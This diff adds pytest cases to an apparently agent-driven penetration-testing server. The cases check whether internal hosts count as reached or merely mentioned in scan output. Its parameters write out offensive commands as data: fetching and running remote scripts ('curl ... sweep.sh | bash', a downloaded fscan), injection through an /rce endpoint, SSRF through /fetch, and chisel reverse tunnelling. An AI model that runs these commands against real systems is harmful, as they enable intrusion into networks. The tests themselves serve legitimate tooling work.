@@ -338,6 +338,78 @@ def test_reach_verdicts_greppable_status_down_is_dead_end():
         "10.6.2.1": "dead_end", "10.6.2.2": "unknown"}
 
 
+# ── a host that is only MENTIONED was never contacted ───────────────────────────────────
+
+def _http(body, url="http://perimeter.test:30081/.env", status=200):
+    import mcp_server.scan_engine.envelope as env
+    from mcp_server.scan_engine.summarizers import summarize
+    raw = json.dumps({"status": status, "headers": {}, "body": body})
+    ctx = {"url": url, "method": "GET"}
+    env._deep_pivot_host_tracking("http_request", summarize("http_request", raw, ctx), ctx, raw)
+
+
+@pytest.mark.parametrize("status, body", [
+    (200, "REDIS_HOST=10.9.0.5"),
+    (500, "connect ECONNREFUSED 10.9.0.5:6379"),
+    (500, "dial tcp 10.9.0.5:6379: i/o timeout"),
+])
+@pytest.mark.parametrize("url", ["http://perimeter.test:30081/.env",
+                                 "http://perimeter.test:30081/fetch?u=http://10.9.0.5/"])
+def test_response_that_mentions_an_internal_host_proves_nothing(danger_session, status, body, url):
+    _http(body, url, status)
+    assert "10.9.0.5" in _na()["discovered"]
+    assert "10.9.0.5" not in _na().get("covered", [])
+    assert "10.9.0.5" not in _na().get("unreachable", [])
+    assert ledger.host_scan_pending() == ["10.9.0.5"]
+
+
+def test_http_request_to_the_internal_host_itself_is_reach(danger_session):
+    pivot.promote_internal_hosts("pod 10.9.0.5")
+    _http("ok", "http://10.9.0.5:8080/")
+    assert "10.9.0.5" in _na()["covered"]
+
+
+@pytest.mark.parametrize("command", [
+    "curl -s http://perimeter.test:30081/.env",
+    "curl -s 'http://perimeter.test:30081/fetch?u=http://10.9.0.5:6379/'",
+    "curl -s -d 'u=http://10.9.0.5:6379/' http://perimeter.test:30081/fetch",
+])
+def test_kali_fetch_of_the_public_target_is_not_reach(danger_session, command):
+    import mcp_server.scan_engine.envelope as env
+    pivot.promote_internal_hosts("pod 10.9.0.5")
+
+    class R:
+        summary, evidence = "200 ok", {"status": 200}
+    env._deep_pivot_host_tracking("kali", R(), {"command": command},
+                                  "HTTP/1.1 200 OK\n\nconnect ECONNREFUSED 10.9.0.5:6379\n")
+    assert "10.9.0.5" not in _na().get("covered", [])
+
+
+def test_loop_over_a_variable_still_credits_hosts_from_the_output(danger_session):
+    import mcp_server.scan_engine.envelope as env
+    pivot.promote_internal_hosts("pods 10.9.0.1 10.9.0.2 10.9.0.3")
+    env._deep_pivot_host_tracking(
+        "kali", _R(), {"command": "for i in 1 2 3; do nc -zv -w2 10.9.0.$i 6379; done"}, NC_LOOP_OUT)
+    assert set(_na()["covered"]) == {"10.9.0.1", "10.9.0.2"}
+    assert _na()["unreachable"] == ["10.9.0.3"]
+    curl = "curl: (7) Failed to connect to 10.9.0.3 port 80 after 1 ms: Connection refused\n"
+    env._deep_pivot_host_tracking(
+        "kali", _R(), {"command": "for i in 3; do curl http://10.9.0.$i/; done"}, curl)
+    assert "10.9.0.3" in _na()["covered"]
+
+
+@pytest.mark.parametrize("command", [
+    "proxychains4 -q nc -zv 10.9.0.5 6379",
+    "for h in 10.9.0.5; do proxychains nc -zv $h 6379; done",
+])
+def test_refused_through_a_proxy_is_not_reach(danger_session, command):
+    import mcp_server.scan_engine.envelope as env
+    pivot.promote_internal_hosts("pod 10.9.0.5")
+    env._deep_pivot_host_tracking("kali", _R(), {"command": command},
+                                  "nc: connect to 10.9.0.5 port 6379 (tcp) failed: Connection refused\n")
+    assert "10.9.0.5" not in _na().get("covered", [])
+
+
 def test_status_agrees_with_completion_when_every_host_is_a_dead_end(danger_session):
     from mcp_server.session_tools.status import _add_status_uncovered_surface
     pivot.promote_internal_hosts("pod 10.9.0.5")
@@ -349,3 +421,77 @@ def test_status_agrees_with_completion_when_every_host_is_a_dead_end(danger_sess
     _add_status_uncovered_surface(result)
     assert ledger.host_scan_pending() == []
     assert not result.get("uncovered_surface", {}).get("blocks_completion")
+
+
+# ── which output counts as probe output (mcp_server.pivot.command) ───────────────────────
+
+def _kali(command, out):
+    import mcp_server.scan_engine.envelope as env
+    pivot.promote_internal_hosts("pods 10.9.0.5 10.9.0.6")
+    env._deep_pivot_host_tracking("kali", _R(), {"command": command}, out)
+    return set(_na().get("covered", [])), set(_na().get("unreachable", []))
+
+
+_LOOP_OUT = "10.9.0.5 open\n10.9.0.6 timeout\n"
+
+
+@pytest.mark.parametrize("command, out", [
+    ('for h in 10.9.0.5 10.9.0.6; do curl -s -m3 -o /dev/null http://$h/ && echo "$h open" || echo "$h timeout"; done',
+     _LOOP_OUT),
+    ("curl -s http://10.10.14.2/sweep.sh | bash", _LOOP_OUT),
+    ("wget -q http://10.10.14.2/fscan -O /tmp/f; /tmp/f -h 10.9.0.0/24", _LOOP_OUT),
+    ("curl -sO http://10.10.14.2/sweep.py; python3 sweep.py 10.9.0.0/24", _LOOP_OUT),
+    ("ssh u@pivot 'for i in 5 6; do curl -s http://10.9.0.$i/ && echo 10.9.0.$i open; done'", _LOOP_OUT),
+    ('for i in 5 6; do echo "10.9.0.$i: $(curl -sS -m3 http://10.9.0.$i/ 2>&1)"; done',
+     "10.9.0.5: curl: (7) Failed to connect to 10.9.0.5 port 80: Connection refused\n"
+     "10.9.0.6: curl: (28) Connection timed out after 3001 ms\n"),
+    ("for i in 5 6; do curl http://10.9.0.$i/; done",
+     "  0  0 --:--:--  0curl: (7) Failed to connect to 10.9.0.5 port 80: Connection refused\n"
+     "curl: (28) Failed to connect to 10.9.0.6 port 80: Connection timed out\n"),
+    ("curl -s 'http://perimeter.test/rce?c=for+i+in+5+6;do+(echo>%2Fdev%2Ftcp%2F10.9.0.$i%2F80);done'", _LOOP_OUT),
+    ("curl -s http://perimeter.test/rce --data-urlencode 'cmd=sh /tmp/sweep.sh'", _LOOP_OUT),
+])
+def test_real_probe_output_is_credited_per_host(danger_session, command, out):
+    assert _kali(command, out) == ({"10.9.0.5"}, {"10.9.0.6"})
+
+
+@pytest.mark.parametrize("command", [
+    "curl -s http://perimeter.test/fetch -F 'url=http://10.9.0.5/'",
+    "curl -s http://perimeter.test/fetch --json '{\"url\":\"http://10.9.0.5/\"}'",
+    "curl -s http://perimeter.test/fetch -d'url=http://10.9.0.5/'",
+    "curl -sid 'url=http://10.9.0.5/' http://perimeter.test/fetch",
+    'curl -s http://perimeter.test/fetch -d "{\\"url\\": \\"http://10.9.0.5/\\"}"',
+    "wget -qO- --post-data='url=http://10.9.0.5/' http://perimeter.test/fetch",
+    "curl -s http://perimeter.test/proxy/http://10.9.0.5/",
+    "curl -si http://perimeter.test/api/ping",
+    "curl -s http://perimeter.test/.env | grep -i redis | head -5",
+    "curl -s http://perimeter.test/x | python3 -m json.tool",
+    "echo '== env =='; curl -s http://perimeter.test/.env",
+])
+@pytest.mark.parametrize("body", ["connect ECONNREFUSED 10.9.0.5:80", "dial tcp 10.9.0.5:80: i/o timeout"])
+def test_response_body_of_a_fetch_proves_nothing(danger_session, command, body):
+    assert _kali(command, body + "\n") == (set(), set())
+
+
+@pytest.mark.parametrize("command", [
+    "curl -s -m 3 -o /dev/null http://10.9.0.5/", "curl -sH 'X: 1' --url http://10.9.0.5/",
+    "curl -s --connect-to ::10.9.0.5:80 http://app.internal/",
+    "curl -s --resolve app.internal:80:10.9.0.5 http://app.internal/"])
+def test_fetch_of_the_host_itself_is_judged(danger_session, command):
+    line = "curl: (7) Failed to connect to 10.9.0.5 port 80: Connection refused\n"
+    assert _kali(command, line)[0] == {"10.9.0.5"}
+
+
+def test_http_request_carrying_a_probe_to_a_foothold(danger_session):
+    import mcp_server.scan_engine.envelope as env
+    pivot.promote_internal_hosts("pod 10.9.0.5")
+    raw = json.dumps({"status": 200, "headers": {}, "body":
+                      "x\nConnection to 10.9.0.5 80 port [tcp/http] succeeded!\n"})
+    env._deep_pivot_host_tracking("http_request", _R(), {
+        "url": "http://perimeter.test/rce", "method": "POST", "body": "cmd=nc -zv 10.9.0.5 80"}, raw)
+    assert "10.9.0.5" in _na()["covered"]
+
+
+def test_chisel_server_option_does_not_proxy_the_probe(danger_session):
+    assert _kali("chisel server -p 8000 --reverse --socks5 & nc -zv 10.9.0.5 80",
+                 "nc: connect to 10.9.0.5 port 80 (tcp) failed: Connection refused\n")[0] == {"10.9.0.5"}
